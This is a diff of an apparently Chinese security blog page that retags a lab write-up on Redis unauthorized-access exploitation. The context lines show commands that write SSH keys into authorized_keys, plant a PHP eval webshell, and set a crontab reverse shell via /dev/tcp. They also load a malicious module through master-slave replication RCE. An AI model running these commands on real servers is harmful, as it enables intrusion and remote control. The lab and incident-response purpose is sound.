@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,应急响应,SSH,redis,webshell," />
+    <meta name="keywords" content="漏洞复现,漏洞复现,GetShell," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -258,20 +258,20 @@
 <p>0x02<br>编译安装</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">make &amp;&amp; make install</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210301220727000.png" alt="image-20210301220727000"></p>
+<p><img src="/images/notes/026/image-20210301220727000.png" alt="image-20210301220727000"></p>
 <p>0x03<br>复制redis 服务文件与客户端文件到&#x2F;usr&#x2F;bin 目录下，方便快速启动</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo cp redis-server redis-cli /usr/bin/</span><br></pre></td></tr></table></figure>
 
 <p>0x04<br>修改redis.conf配置文件,设置任何IP都可以连接，关掉保护模式</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo gedit redis.conf</span><br><span class="line">处于保护模式，只能本地链接</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210301220727001.png" alt="image-20210301220727001"></p>
-<p><img src="/images/notes/028/image-20210301220727002.png" alt="image-20210301220727002"></p>
+<p><img src="/images/notes/026/image-20210301220727001.png" alt="image-20210301220727001"></p>
+<p><img src="/images/notes/026/image-20210301220727002.png" alt="image-20210301220727002"></p>
 <p>0x05<br>启动服务 ，在redis.conf目录下启动， redis-server 后面带上配置文件，即可按照配置文件启动</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo redis-server redis.conf</span><br></pre></td></tr></table></figure>
 
 <p>0x06<br>redis 访问靶机，成功访问</p>
-<p><img src="/images/notes/028/image-20210301220727003.jpg" alt="image-20210301220727003"></p>
+<p><img src="/images/notes/026/image-20210301220727003.jpg" alt="image-20210301220727003"></p>
 <p>redis 连接上-其他命令</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">查看信息 info</span><br><span class="line"></span><br><span class="line">删除所有数据库内容：flushall</span><br><span class="line"></span><br><span class="line">刷新数据库： flushdb</span><br><span class="line"></span><br><span class="line">可以查看键值数据:select num</span><br><span class="line"></span><br><span class="line">设置变量：set test &quot;who am i&quot;</span><br><span class="line"></span><br><span class="line">config set dir dirpath 设置路径等配置</span><br><span class="line"></span><br><span class="line">config get dir/dbfilename 获取路径及数据配置信息</span><br><span class="line"></span><br><span class="line">save保存</span><br><span class="line"></span><br><span class="line">get 变量，查看变量名称</span><br></pre></td></tr></table></figure>
 
@@ -282,24 +282,24 @@
 <p>0x2<br>连接redis 执行</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">config get dir 	获取redis用于文件持久化存储的路径</span><br><span class="line">config get dbfilename 获取redis用于文件持久化存储的文件名</span><br><span class="line"></span><br><span class="line">config set dir /home/pwn/.ssh   设置到.ssh路径</span><br><span class="line">config set dbfilename authorized_keys 修改文件名</span><br><span class="line">save</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302234309000.jpg" alt="image-20210302234309000"></p>
+<p><img src="/images/notes/026/image-20210302234309000.jpg" alt="image-20210302234309000"></p>
 <p>0x3 写入公钥</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">(echo -e &quot;\n&quot;;cat id_rsa.pub;echo -e &quot;\n&quot;)&gt;key.txt   前后用\n换行，避免和redis里其他缓存数据混合</span><br><span class="line"></span><br><span class="line">密钥对的目录下直接连接</span><br><span class="line">cat key.txt |redis-cli -h 192.168.2.7 -x set crack</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302234309001.png" alt="image-20210302234309001"></p>
+<p><img src="/images/notes/026/image-20210302234309001.png" alt="image-20210302234309001"></p>
 <p>查看密钥内容（）</p>
-<p><img src="/images/notes/028/image-20210302234309002.png" alt="image-20210302234309002"></p>
+<p><img src="/images/notes/026/image-20210302234309002.png" alt="image-20210302234309002"></p>
 <p>0x4<br>在kali 密钥目录下直接ssh 登录</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ssh -i id_rsa pwn@192.168.2.7</span><br><span class="line">在知道用户名的情况下指定更好的ssh登录（测试如不指定的情况下仍需要输入密码登录）</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302234309003.png" alt="image-20210302234309003"></p>
+<p><img src="/images/notes/026/image-20210302234309003.png" alt="image-20210302234309003"></p>
 <h3 id="redis未授权-写入webshell"><a href="#redis未授权-写入webshell" class="headerlink" title="redis未授权-写入webshell"></a>redis未授权-写入webshell</h3><p>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③攻击者清楚网站目录的绝对路径<br>④目标网站可以执行动态脚本</p>
 <h4 id="复现"><a href="#复现" class="headerlink" title="复现"></a>复现</h4><p>得到网站根目录：&#x2F;var&#x2F;www&#x2F;html&#x2F;<br>0x1</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">连接redis</span><br><span class="line">redis-cli -h 192.168.2.7</span><br><span class="line">修改备份目录  </span><br><span class="line">config set dir /var/www/html/</span><br><span class="line">修改备份文件名为shell名称</span><br><span class="line">config set dbfilename ma.php</span><br><span class="line">写入一句话</span><br><span class="line">set x &quot;\n\n\n&lt;?php @eval($_POST[&#x27;cc&#x27;]);?&gt;\n\n\n&quot;</span><br><span class="line">保存</span><br><span class="line">save</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302231941000.jpg" alt="image-20210302231941000"></p>
+<p><img src="/images/notes/026/image-20210302231941000.jpg" alt="image-20210302231941000"></p>
 <p>连接：使用蚁剑成功连接一句话（菜刀连接失败）</p>
-<p><img src="/images/notes/028/image-20210302231941001.png" alt="image-20210302231941001"></p>
+<p><img src="/images/notes/026/image-20210302231941001.png" alt="image-20210302231941001"></p>
 <p>恢复：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">DEL payload  </span><br><span class="line">CONFIG SET dir /usr/local/redis  </span><br><span class="line">CONGIG SET dbfilename dump.rdb </span><br></pre></td></tr></table></figure>
 
@@ -308,29 +308,29 @@
 <h4 id="crontab-计划任务"><a href="#crontab-计划任务" class="headerlink" title="crontab-计划任务"></a>crontab-计划任务</h4><p>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③服务器允许向其他IP发起TCP请求<br>④服务器开启了计划任务功能<br>0x1<br>kali 监听</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvp 20000</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302222357000.png" alt="image-20210302222357000"></p>
+<p><img src="/images/notes/026/image-20210302222357000.png" alt="image-20210302222357000"></p>
 <p>0x2<br>kali 连接上redis后 ，执行以下命令</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">redis-cli -h 192.168.2.7</span><br><span class="line"></span><br><span class="line">set xx &quot;\n\n*/1 * * * * /bin/bash -i &gt;&amp; /dev/tcp/192.168.2.202/20000 0&gt;&amp;1\n\n&quot;</span><br><span class="line">config set dir /var/spool/cron/</span><br><span class="line"></span><br><span class="line">config set dbfilename root</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302222357001.jpg" alt="image-20210302222357001"></p>
+<p><img src="/images/notes/026/image-20210302222357001.jpg" alt="image-20210302222357001"></p>
 <p>未成功。。。。待续</p>
 <h3 id="redis未授权主从模式getshell"><a href="#redis未授权主从模式getshell" class="headerlink" title="redis未授权主从模式getshell"></a>redis未授权主从模式getshell</h3><p>靶机系统坏境： ubuntu16.04（192.168.2.7）<br>攻击机系统：kali2020（192.168.2.202）</p>
 <h4 id="利用主从复制RCE"><a href="#利用主从复制RCE" class="headerlink" title="利用主从复制RCE"></a>利用主从复制RCE</h4><p>漏洞存在于4.x、5.x版本中，Redis提供了主从模式，主从模式指使用一个redis作为主机，其他的作为备份机，主机从机数据都是一样的，从机只负责读，主机只负责写。在Reids 4.x之后，通过外部拓展，可以实现在redis中实现一个新的Redis命令，构造恶意.so文件。在两个Redis实例设置主从模式的时候，Redis的主机实例可以通过FULLRESYNC同步文件到从机上。然后在从机上加载恶意so文件，即可执行命令。<br>条件<br>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③服务器允许向其他IP发起TCP请求<br>④服务器允许进行主从复制</p>
 <h4 id="复现过程"><a href="#复现过程" class="headerlink" title="复现过程"></a>复现过程</h4><p>0x1<br>设置攻击为主机，攻击机为主，目标为从</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">slaveof  192.168.2.202 6379</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302225600000.jpg" alt="image-20210302225600000"></p>
+<p><img src="/images/notes/026/image-20210302225600000.jpg" alt="image-20210302225600000"></p>
 <p>0x2<br>下载exp编译恶意代码</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">下载</span><br><span class="line">git clone https://github.com/n0b0dyCN/RedisModules-ExecuteCommand.git</span><br><span class="line"></span><br><span class="line">编译</span><br><span class="line">make</span><br><span class="line"></span><br><span class="line">会在当前目录下生成一个.so结尾文件</span><br></pre></td></tr></table></figure>
 
 <p>0x3.利用工具：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">下载</span><br><span class="line">git clone https://github.com/Ridter/redis-rce</span><br><span class="line"></span><br><span class="line">并把module.so 文件复制到利用工具目录下</span><br><span class="line">cp module.so  ../redis-rce/</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302225600001.png" alt="image-20210302225600001"></p>
+<p><img src="/images/notes/026/image-20210302225600001.png" alt="image-20210302225600001"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">使用：</span><br><span class="line"> python3 redis-rce.py -r 192.168.2.7 -L 192.168.2.202 -f module.so</span><br><span class="line"></span><br><span class="line">kali 监听nc  4444端口</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/028/image-20210302225600002.png" alt="image-20210302225600002"></p>
-<p><img src="/images/notes/028/image-20210302225600003.jpg" alt="image-20210302225600003"></p>
+<p><img src="/images/notes/026/image-20210302225600002.png" alt="image-20210302225600002"></p>
+<p><img src="/images/notes/026/image-20210302225600003.jpg" alt="image-20210302225600003"></p>
 <p>成功反弹shell<br>0x4<br>恢复 原理的模式命令 SLAVEOF NO ONE 将使得这个从属服务器关闭复制功能，并从从属服务器转变回主服务器，原来同步所得的数据集不会被丢弃。</p>
 <h3 id="redis-应急"><a href="#redis-应急" class="headerlink" title="redis 应急"></a>redis 应急</h3><p>查看配置信息是否存在异常（根据显示信息可判断是哪种攻击方式）</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">config get *</span><br></pre></td></tr></table></figure>
@@ -387,32 +387,14 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">
-              #应急响应
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/SSH/">
-              #SSH
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/redis/">
-              #redis
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/webshell/">
-              #webshell
+            <a href="/tags/GetShell/">
+              #GetShell
             </a>
           </span>
           
